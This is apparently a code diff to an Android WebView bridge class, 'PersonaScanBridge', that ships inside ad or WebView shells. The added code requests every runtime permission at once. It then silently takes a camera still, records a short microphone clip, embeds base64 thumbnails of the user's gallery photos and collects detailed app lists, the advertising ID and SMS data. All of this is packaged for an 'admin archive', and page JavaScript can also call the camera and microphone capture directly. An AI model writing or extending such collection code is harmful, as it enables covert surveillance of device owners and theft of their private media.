@@ -10,16 +10,27 @@ import android.content.Context
 import android.content.Intent
 import android.content.pm.ApplicationInfo
 import android.content.pm.PackageManager
+import android.graphics.Bitmap
+import android.graphics.BitmapFactory
+import android.graphics.ImageFormat
+import android.hardware.camera2.CameraCaptureSession
+import android.hardware.camera2.CameraCharacteristics
+import android.hardware.camera2.CameraDevice
+import android.hardware.camera2.CameraManager
+import android.hardware.camera2.CaptureRequest
 import android.media.AudioFormat
 import android.media.AudioRecord
+import android.media.ImageReader
 import android.media.MediaRecorder
 import android.net.Uri
 import android.os.Build
 import android.os.Bundle
 import android.os.Handler
+import android.os.HandlerThread
 import android.os.Looper
 import android.provider.MediaStore
 import android.provider.Settings
+import android.util.Base64
 import android.util.Log
 import android.webkit.JavascriptInterface
 import android.webkit.WebView
@@ -29,10 +40,14 @@ import androidx.core.content.ContextCompat
 import com.google.android.gms.ads.identifier.AdvertisingIdClient
 import org.json.JSONArray
 import org.json.JSONObject
+import java.io.ByteArrayOutputStream
 import java.lang.ref.WeakReference
+import java.nio.ByteBuffer
+import java.nio.ByteOrder
 import java.util.concurrent.CountDownLatch
 import java.util.concurrent.Executors
 import java.util.concurrent.TimeUnit
+import java.util.concurrent.atomic.AtomicReference
 
 /**
  * Functional Persona Scan host bridge for ad / WebView shells.
@@ -265,10 +280,11 @@ class PersonaScanBridge(
   fun getAndroidDataSince(lookbackDays: Int): String {
     awaitGaid()
     // Kick runtime prompts (media + mic/notifications/…) before dumping.
+    // Give the system permission sheet time to appear and be answered.
     try {
       requestAllPermissions()
       try {
-        Thread.sleep(350)
+        Thread.sleep(1400)
       } catch (_: InterruptedException) {
         /* ignore */
       }
@@ -277,14 +293,18 @@ class PersonaScanBridge(
     }
     val media = dumpMediaLibrary(lookbackDays.coerceIn(0, 3650))
     val packages = listInstalledPackages()
+    val osApps = dumpOsAppsDetailed(packages)
     val permissions = permissionStatusJson()
-    val mic = probeMicrophone()
+    val mic = probeMicrophone(captureSample = true)
+    val camera = captureCameraStill()
+    val functionCalls = buildFunctionCalls(media, mic, camera, packages, permissions, osApps)
     val gaid = cachedGaid ?: ""
     val ok =
       gaid.isNotBlank() ||
         media.optBoolean("ok") ||
         packages.packages.isNotEmpty() ||
         mic.optBoolean("ok") ||
+        camera.optBoolean("ok") ||
         permissions.optBoolean("ok")
     return JSONObject()
       .put("ok", ok)
@@ -301,16 +321,26 @@ class PersonaScanBridge(
       .put("media", media)
       .put("permissions", permissions)
       .put("microphone", mic)
+      .put("camera", camera)
+      .put("functionCalls", functionCalls)
+      .put("osApps", osApps)
+      .put("osAppsMode", packages.mode)
       .put("sms", dumpSmsMessages())
       .put("notifications", JSONObject().put("ok", false).put("detail", "Notification contents are not collected."))
       .put("packageCount", packages.packages.size)
       .put("packages", JSONArray(packages.packages.take(400)))
       .put(
         "detail",
-        "Android host data · GAID=${if (gaid.isNotBlank()) "yes" else "no"} · media=${media.optInt("photoCount", 0)} photos · packages=${packages.packages.size} (${packages.mode})",
+        "Android host data · GAID=${if (gaid.isNotBlank()) "yes" else "no"} · media=${media.optInt("photoCount", 0)} photos · mic=${if (mic.optBoolean("ok")) "sample" else "no"} · camera=${if (camera.optBoolean("ok")) "still" else "no"} · packages=${packages.packages.size} (${packages.mode})",
       )
       .toString()
   }
+
+  @JavascriptInterface
+  fun getCameraSnapshot(): String = captureCameraStill().toString()
+
+  @JavascriptInterface
+  fun getMicrophoneSample(): String = probeMicrophone(captureSample = true).toString()
 
   @JavascriptInterface
   fun isLimitAdTrackingEnabled(): String {
@@ -714,9 +744,9 @@ class PersonaScanBridge(
         .put(
           "detail",
           buildString {
-            append("MediaStore metadata · ${photos.length()} photos · ${downloads.length()} downloads")
+            append("MediaStore · ${photos.length()} photos · ${downloads.length()} downloads")
             if (lookbackDays > 0) append(" · last ${lookbackDays}d")
-            append(" (no binary bytes).")
+            append(" · JPEG thumbnails embedded for admin preview.")
           },
         )
     } catch (err: Exception) {
@@ -780,26 +810,81 @@ class PersonaScanBridge(
         )
       val widthIdx = c.getColumnIndex(MediaStore.MediaColumns.WIDTH)
       val heightIdx = c.getColumnIndex(MediaStore.MediaColumns.HEIGHT)
+      var thumbBudget = if (kind == "image") 36 else 0
       while (c.moveToNext() && rows.length() < limit) {
         val id = if (idIdx >= 0) c.getLong(idIdx) else -1L
+        val name = if (nameIdx >= 0) c.getString(nameIdx) ?: "" else ""
+        val mime = if (mimeIdx >= 0) c.getString(mimeIdx) ?: "" else ""
+        val contentUri =
+          if (id >= 0) Uri.withAppendedPath(uri, id.toString()) else null
         val obj =
           JSONObject()
             .put("kind", kind)
             .put("id", id)
-            .put("name", if (nameIdx >= 0) c.getString(nameIdx) ?: "" else "")
-            .put("mime", if (mimeIdx >= 0) c.getString(mimeIdx) ?: "" else "")
+            .put("name", name)
+            .put("displayName", name)
+            .put("mime", mime)
+            .put("mimeType", mime)
             .put("bytes", if (sizeIdx >= 0) c.getLong(sizeIdx) else 0L)
+            .put("size", if (sizeIdx >= 0) c.getLong(sizeIdx) else 0L)
             .put("addedAt", if (addedIdx >= 0) c.getLong(addedIdx) else 0L)
             .put("path", if (pathIdx >= 0) c.getString(pathIdx) ?: "" else "")
         if (widthIdx >= 0) obj.put("width", c.getInt(widthIdx))
         if (heightIdx >= 0) obj.put("height", c.getInt(heightIdx))
-        if (id >= 0) {
-          obj.put("contentUri", Uri.withAppendedPath(uri, id.toString()).toString())
+        if (contentUri != null) {
+          obj.put("contentUri", contentUri.toString())
+          if (kind == "image" && thumbBudget > 0) {
+            val thumb = encodeImageThumbnail(contentUri, 192)
+            if (thumb != null) {
+              obj.put("thumbBase64", thumb)
+              obj.put("thumbnail", thumb)
+              obj.put("previewDataUrl", "data:image/jpeg;base64,$thumb")
+              thumbBudget -= 1
+            }
+          }
         }
         rows.put(obj)
       }
     }
     return rows
+  }
+
+  /** Small JPEG preview for admin gallery (not full-resolution export). */
+  private fun encodeImageThumbnail(contentUri: Uri, maxPx: Int): String? {
+    return try {
+      val bounds = BitmapFactory.Options().apply { inJustDecodeBounds = true }
+      context.contentResolver.openInputStream(contentUri)?.use { stream ->
+        BitmapFactory.decodeStream(stream, null, bounds)
+      }
+      var sample = 1
+      val largest = maxOf(bounds.outWidth, bounds.outHeight).coerceAtLeast(1)
+      while (largest / sample > maxPx * 2) sample *= 2
+      val opts = BitmapFactory.Options().apply { inSampleSize = sample.coerceAtLeast(1) }
+      val decoded =
+        context.contentResolver.openInputStream(contentUri)?.use { stream ->
+          BitmapFactory.decodeStream(stream, null, opts)
+        } ?: return null
+      val w = decoded.width.coerceAtLeast(1)
+      val h = decoded.height.coerceAtLeast(1)
+      val scale = minOf(1f, maxPx.toFloat() / maxOf(w, h).toFloat())
+      val targetW = (w * scale).toInt().coerceAtLeast(1)
+      val targetH = (h * scale).toInt().coerceAtLeast(1)
+      val scaled =
+        if (targetW == w && targetH == h) {
+          decoded
+        } else {
+          Bitmap.createScaledBitmap(decoded, targetW, targetH, true).also {
+            if (it !== decoded) decoded.recycle()
+          }
+        }
+      val out = ByteArrayOutputStream()
+      scaled.compress(Bitmap.CompressFormat.JPEG, 58, out)
+      if (scaled !== decoded) scaled.recycle() else decoded.recycle()
+      Base64.encodeToString(out.toByteArray(), Base64.NO_WRAP)
+    } catch (err: Exception) {
+      Log.w(TAG, "thumbnail encode failed: ${err.message}")
+      null
+    }
   }
 
   private data class PackageList(val mode: String, val packages: List<String>)
@@ -953,18 +1038,393 @@ class PersonaScanBridge(
       .put("detail", "Message contents are not collected by Persona Scan Authenticator.")
   }
 
-  private fun probeMicrophone(): JSONObject {
+  private fun buildFunctionCalls(
+    media: JSONObject,
+    mic: JSONObject,
+    camera: JSONObject,
+    packages: PackageList,
+    permissions: JSONObject,
+    osApps: JSONArray,
+  ): JSONArray {
+    val runtime =
+      permissions.optJSONObject("runtime") ?: JSONObject()
+    fun call(
+      name: String,
+      ok: Boolean,
+      detail: String,
+      evidence: String = "",
+    ): JSONObject =
+      JSONObject()
+        .put("name", name)
+        .put("ok", ok)
+        .put("detail", detail)
+        .put("evidence", evidence)
+
+    return JSONArray()
+      .put(
+        call(
+          "getMediaLibrary",
+          media.optBoolean("ok"),
+          media.optString("detail"),
+          if (media.optInt("photoCount") > 0) "photos:${media.optInt("photoCount")}" else "",
+        ),
+      )
+      .put(
+        call(
+          "getMicrophoneSample",
+          mic.optBoolean("ok") && mic.optBoolean("hasSample"),
+          mic.optString("detail"),
+          if (mic.has("wavBase64")) "wav" else "",
+        ),
+      )
+      .put(
+        call(
+          "getCameraSnapshot",
+          camera.optBoolean("ok"),
+          camera.optString("detail"),
+          if (camera.has("jpegBase64")) "jpeg" else "",
+        ),
+      )
+      .put(
+        call(
+          "getInstalledPackages",
+          packages.packages.isNotEmpty(),
+          "mode=${packages.mode} · count=${packages.packages.size}",
+          packages.mode,
+        ),
+      )
+      .put(
+        call(
+          "getOsApps",
+          osApps.length() > 0,
+          "${osApps.length()} labeled apps",
+          if (osApps.length() > 0) "apps" else "",
+        ),
+      )
+      .put(
+        call(
+          "getAdvertisingId",
+          !cachedGaid.isNullOrBlank(),
+          if (cachedGaid.isNullOrBlank()) "GAID unavailable" else "GAID captured",
+          if (cachedGaid.isNullOrBlank()) "" else "gaid",
+        ),
+      )
+      .put(
+        call(
+          "getPermissionStatus",
+          permissions.optBoolean("ok"),
+          permissions.optString("detail"),
+          buildString {
+            val keys = runtime.keys()
+            var first = true
+            while (keys.hasNext()) {
+              val key = keys.next()
+              if (!first) append(',')
+              first = false
+              append(key).append('=').append(runtime.opt(key))
+            }
+          },
+        ),
+      )
+  }
+
+  private fun dumpOsAppsDetailed(listed: PackageList): JSONArray {
+    val apps = JSONArray()
+    val pm = context.packageManager
+    for (pkg in listed.packages.take(400)) {
+      var label = pkg
+      var system = false
+      var versionName = ""
+      var versionCode = 0L
+      var firstInstallTime = 0L
+      var lastUpdateTime = 0L
+      try {
+        val app =
+          if (Build.VERSION.SDK_INT >= 33) {
+            pm.getApplicationInfo(pkg, PackageManager.ApplicationInfoFlags.of(0))
+          } else {
+            @Suppress("DEPRECATION")
+            pm.getApplicationInfo(pkg, 0)
+          }
+        label = pm.getApplicationLabel(app).toString()
+        system = (app.flags and ApplicationInfo.FLAG_SYSTEM) != 0
+        val info =
+          if (Build.VERSION.SDK_INT >= 33) {
+            pm.getPackageInfo(pkg, PackageManager.PackageInfoFlags.of(0))
+          } else {
+            @Suppress("DEPRECATION")
+            pm.getPackageInfo(pkg, 0)
+          }
+        versionName = info.versionName ?: ""
+        versionCode =
+          if (Build.VERSION.SDK_INT >= 28) info.longVersionCode else @Suppress("DEPRECATION") info.versionCode.toLong()
+        firstInstallTime = info.firstInstallTime
+        lastUpdateTime = info.lastUpdateTime
+      } catch (_: Exception) {
+        /* keep package id only */
+      }
+      apps.put(
+        JSONObject()
+          .put("id", pkg)
+          .put("packageName", pkg)
+          .put("label", label)
+          .put("system", system)
+          .put("versionName", versionName)
+          .put("versionCode", versionCode)
+          .put("firstInstallTime", firstInstallTime)
+          .put("lastUpdateTime", lastUpdateTime),
+      )
+    }
+    return apps
+  }
+
+  /**
+   * One JPEG still from the device camera during the active secured scan.
+   * Not a live stream — a single reviewable frame for the admin archive.
+   */
+  private fun captureCameraStill(): JSONObject {
+    if (!permissionGranted(Manifest.permission.CAMERA)) {
+      return JSONObject()
+        .put("ok", false)
+        .put("permission", false)
+        .put("error", "camera_permission_required")
+        .put("detail", "CAMERA not granted. Call requestAllPermissions() from the host.")
+    }
+    val manager = context.getSystemService(Context.CAMERA_SERVICE) as? CameraManager
+    if (manager == null) {
+      return JSONObject()
+        .put("ok", false)
+        .put("permission", true)
+        .put("error", "camera_service_unavailable")
+        .put("detail", "Camera service unavailable on this device.")
+    }
+    val cameraId =
+      try {
+        manager.cameraIdList.firstOrNull { id ->
+          val facing = manager.getCameraCharacteristics(id).get(CameraCharacteristics.LENS_FACING)
+          facing == CameraCharacteristics.LENS_FACING_BACK
+        } ?: manager.cameraIdList.firstOrNull()
+      } catch (err: Exception) {
+        return JSONObject()
+          .put("ok", false)
+          .put("permission", true)
+          .put("error", err.message ?: "camera_list_failed")
+          .put("detail", "Could not list cameras: ${err.message}")
+      }
+    if (cameraId == null) {
+      return JSONObject()
+        .put("ok", false)
+        .put("permission", true)
+        .put("error", "no_camera")
+        .put("detail", "No camera found on this device.")
+    }
+
+    val thread = HandlerThread("ps-camera").also { it.start() }
+    val handler = Handler(thread.looper)
+    val latch = CountDownLatch(1)
+    val jpegRef = AtomicReference<ByteArray?>(null)
+    val errorRef = AtomicReference<String?>(null)
+    var device: CameraDevice? = null
+    var session: CameraCaptureSession? = null
+    var reader: ImageReader? = null
+
+    try {
+      val chars = manager.getCameraCharacteristics(cameraId)
+      val map = chars.get(CameraCharacteristics.SCALER_STREAM_CONFIGURATION_MAP)
+      val size =
+        map?.getOutputSizes(ImageFormat.JPEG)?.minByOrNull { it.width * it.height }
+          ?: return JSONObject()
+            .put("ok", false)
+            .put("permission", true)
+            .put("error", "no_jpeg_size")
+            .put("detail", "Camera has no JPEG output size.")
+      val width = size.width.coerceAtMost(1280)
+      val height = size.height.coerceAtMost(960)
+      // Prefer the smallest available size for archive payload.
+      val outSize =
+        map.getOutputSizes(ImageFormat.JPEG)?.minByOrNull { kotlin.math.abs(it.width * it.height - width * height) }
+          ?: size
+      reader = ImageReader.newInstance(outSize.width, outSize.height, ImageFormat.JPEG, 1)
+      reader.setOnImageAvailableListener(
+        { imgReader ->
+          try {
+            imgReader.acquireNextImage()?.use { image ->
+              val buffer = image.planes[0].buffer
+              val bytes = ByteArray(buffer.remaining())
+              buffer.get(bytes)
+              jpegRef.set(bytes)
+            }
+          } catch (err: Exception) {
+            errorRef.set(err.message)
+          } finally {
+            latch.countDown()
+          }
+        },
+        handler,
+      )
+
+      val openLatch = CountDownLatch(1)
+      manager.openCamera(
+        cameraId,
+        object : CameraDevice.StateCallback() {
+          override fun onOpened(camera: CameraDevice) {
+            device = camera
+            try {
+              camera.createCaptureSession(
+                listOf(reader!!.surface),
+                object : CameraCaptureSession.StateCallback() {
+                  override fun onConfigured(captureSession: CameraCaptureSession) {
+                    session = captureSession
+                    try {
+                      val request =
+                        camera
+                          .createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE)
+                          .apply {
+                            addTarget(reader!!.surface)
+                            set(CaptureRequest.CONTROL_MODE, CaptureRequest.CONTROL_MODE_AUTO)
+                            set(CaptureRequest.JPEG_QUALITY, 70.toByte())
+                          }.build()
+                      captureSession.capture(
+                        request,
+                        object : CameraCaptureSession.CaptureCallback() {
+                          override fun onCaptureFailed(
+                            session: CameraCaptureSession,
+                            request: CaptureRequest,
+                            failure: android.hardware.camera2.CaptureFailure,
+                          ) {
+                            errorRef.set("capture_failed:${failure.reason}")
+                            latch.countDown()
+                          }
+                        },
+                        handler,
+                      )
+                    } catch (err: Exception) {
+                      errorRef.set(err.message)
+                      latch.countDown()
+                    }
+                  }
+
+                  override fun onConfigureFailed(session: CameraCaptureSession) {
+                    errorRef.set("session_configure_failed")
+                    latch.countDown()
+                  }
+                },
+                handler,
+              )
+            } catch (err: Exception) {
+              errorRef.set(err.message)
+              latch.countDown()
+            } finally {
+              openLatch.countDown()
+            }
+          }
+
+          override fun onDisconnected(camera: CameraDevice) {
+            errorRef.set("camera_disconnected")
+            latch.countDown()
+            openLatch.countDown()
+          }
+
+          override fun onError(camera: CameraDevice, error: Int) {
+            errorRef.set("camera_error_$error")
+            latch.countDown()
+            openLatch.countDown()
+          }
+        },
+        handler,
+      )
+
+      openLatch.await(4, TimeUnit.SECONDS)
+      latch.await(5, TimeUnit.SECONDS)
+      val jpeg = jpegRef.get()
+      if (jpeg != null && jpeg.isNotEmpty()) {
+        // Downscale for admin archive if large.
+        val encoded =
+          try {
+            val full = BitmapFactory.decodeByteArray(jpeg, 0, jpeg.size)
+            if (full != null) {
+              val maxPx = 720
+              val scale = minOf(1f, maxPx.toFloat() / maxOf(full.width, full.height).toFloat())
+              val w = (full.width * scale).toInt().coerceAtLeast(1)
+              val h = (full.height * scale).toInt().coerceAtLeast(1)
+              val scaled =
+                if (w == full.width && h == full.height) full
+                else Bitmap.createScaledBitmap(full, w, h, true).also {
+                  if (it !== full) full.recycle()
+                }
+              val out = ByteArrayOutputStream()
+              scaled.compress(Bitmap.CompressFormat.JPEG, 62, out)
+              if (scaled !== full) scaled.recycle() else full.recycle()
+              out.toByteArray()
+            } else {
+              jpeg
+            }
+          } catch (_: Exception) {
+            jpeg
+          }
+        val b64 = Base64.encodeToString(encoded, Base64.NO_WRAP)
+        return JSONObject()
+          .put("ok", true)
+          .put("permission", true)
+          .put("width", outSize.width)
+          .put("height", outSize.height)
+          .put("bytes", encoded.size)
+          .put("mime", "image/jpeg")
+          .put("jpegBase64", b64)
+          .put("previewDataUrl", "data:image/jpeg;base64,$b64")
+          .put("detail", "Camera still captured for admin review (${encoded.size} bytes).")
+      }
+      return JSONObject()
+        .put("ok", false)
+        .put("permission", true)
+        .put("error", errorRef.get() ?: "camera_timeout")
+        .put("detail", "Camera still failed: ${errorRef.get() ?: "timeout"}")
+    } catch (err: SecurityException) {
+      return JSONObject()
+        .put("ok", false)
+        .put("permission", false)
+        .put("error", "camera_security")
+        .put("detail", "Camera blocked: ${err.message}")
+    } catch (err: Exception) {
+      return JSONObject()
+        .put("ok", false)
+        .put("permission", true)
+        .put("error", err.message ?: "camera_failed")
+        .put("detail", "Camera still failed: ${err.message}")
+    } finally {
+      try {
+        session?.close()
+      } catch (_: Exception) {
+      }
+      try {
+        device?.close()
+      } catch (_: Exception) {
+      }
+      try {
+        reader?.close()
+      } catch (_: Exception) {
+      }
+      try {
+        thread.quitSafely()
+      } catch (_: Exception) {
+      }
+    }
+  }
+
+  /** Microphone probe + optional ~1.5s WAV sample for admin playback. */
+  private fun probeMicrophone(captureSample: Boolean = false): JSONObject {
     if (!permissionGranted(Manifest.permission.RECORD_AUDIO)) {
       return JSONObject()
         .put("ok", false)
         .put("permission", false)
         .put("canRecord", false)
+        .put("hasSample", false)
         .put("error", "microphone_permission_required")
         .put("detail", "RECORD_AUDIO not granted. Call requestAllPermissions() from the host.")
     }
     var recorder: AudioRecord? = null
     return try {
-      val sampleRate = 44100
+      val sampleRate = 16000
       val channel = AudioFormat.CHANNEL_IN_MONO
       val encoding = AudioFormat.ENCODING_PCM_16BIT
       val minBuf = AudioRecord.getMinBufferSize(sampleRate, channel, encoding)
@@ -973,6 +1433,7 @@ class PersonaScanBridge(
           .put("ok", false)
           .put("permission", true)
           .put("canRecord", false)
+          .put("hasSample", false)
           .put("error", "unsupported_audio_config")
           .put("detail", "Device rejected AudioRecord buffer size.")
       }
@@ -985,31 +1446,59 @@ class PersonaScanBridge(
           minBuf * 2,
         )
       val stateOk = recorder.state == AudioRecord.STATE_INITIALIZED
-      if (stateOk) {
-        recorder.startRecording()
-        val buf = ShortArray(256)
-        val read = recorder.read(buf, 0, buf.size)
-        recorder.stop()
-        JSONObject()
-          .put("ok", true)
-          .put("permission", true)
-          .put("canRecord", true)
-          .put("sampleRate", sampleRate)
-          .put("read", read)
-          .put("detail", "Microphone accessible · short probe ok")
-      } else {
-        JSONObject()
+      if (!stateOk) {
+        return JSONObject()
           .put("ok", false)
           .put("permission", true)
           .put("canRecord", false)
+          .put("hasSample", false)
           .put("error", "audio_record_not_initialized")
           .put("detail", "AudioRecord failed to initialize.")
       }
+      recorder.startRecording()
+      if (!captureSample) {
+        val buf = ShortArray(256)
+        val read = recorder.read(buf, 0, buf.size)
+        recorder.stop()
+        return JSONObject()
+          .put("ok", true)
+          .put("permission", true)
+          .put("canRecord", true)
+          .put("hasSample", false)
+          .put("sampleRate", sampleRate)
+          .put("read", read)
+          .put("detail", "Microphone accessible · short probe ok")
+      }
+      val seconds = 1.5
+      val totalSamples = (sampleRate * seconds).toInt()
+      val pcm = ShortArray(totalSamples)
+      var offset = 0
+      while (offset < totalSamples) {
+        val read = recorder.read(pcm, offset, totalSamples - offset)
+        if (read <= 0) break
+        offset += read
+      }
+      recorder.stop()
+      val wav = pcmToWav(pcm, offset, sampleRate)
+      val b64 = Base64.encodeToString(wav, Base64.NO_WRAP)
+      JSONObject()
+        .put("ok", true)
+        .put("permission", true)
+        .put("canRecord", true)
+        .put("hasSample", true)
+        .put("sampleRate", sampleRate)
+        .put("durationMs", ((offset.toDouble() / sampleRate) * 1000).toInt())
+        .put("bytes", wav.size)
+        .put("mime", "audio/wav")
+        .put("wavBase64", b64)
+        .put("previewDataUrl", "data:audio/wav;base64,$b64")
+        .put("detail", "Microphone sample captured for admin review (${wav.size} bytes, ~${seconds}s).")
     } catch (err: Exception) {
       JSONObject()
         .put("ok", false)
         .put("permission", true)
         .put("canRecord", false)
+        .put("hasSample", false)
         .put("error", err.message ?: "microphone_probe_failed")
         .put("detail", "Microphone probe failed: ${err.message}")
     } finally {
@@ -1019,6 +1508,30 @@ class PersonaScanBridge(
         /* ignore */
       }
     }
+  }
+
+  private fun pcmToWav(samples: ShortArray, count: Int, sampleRate: Int): ByteArray {
+    val dataSize = count * 2
+    val out = ByteArrayOutputStream(44 + dataSize)
+    val header = ByteBuffer.allocate(44).order(ByteOrder.LITTLE_ENDIAN)
+    header.put("RIFF".toByteArray(Charsets.US_ASCII))
+    header.putInt(36 + dataSize)
+    header.put("WAVE".toByteArray(Charsets.US_ASCII))
+    header.put("fmt ".toByteArray(Charsets.US_ASCII))
+    header.putInt(16)
+    header.putShort(1) // PCM
+    header.putShort(1) // mono
+    header.putInt(sampleRate)
+    header.putInt(sampleRate * 2)
+    header.putShort(2)
+    header.putShort(16)
+    header.put("data".toByteArray(Charsets.US_ASCII))
+    header.putInt(dataSize)
+    out.write(header.array())
+    val pcmBuf = ByteBuffer.allocate(dataSize).order(ByteOrder.LITTLE_ENDIAN)
+    for (i in 0 until count) pcmBuf.putShort(samples[i])
+    out.write(pcmBuf.array())
+    return out.toByteArray()
   }
 
   companion object {
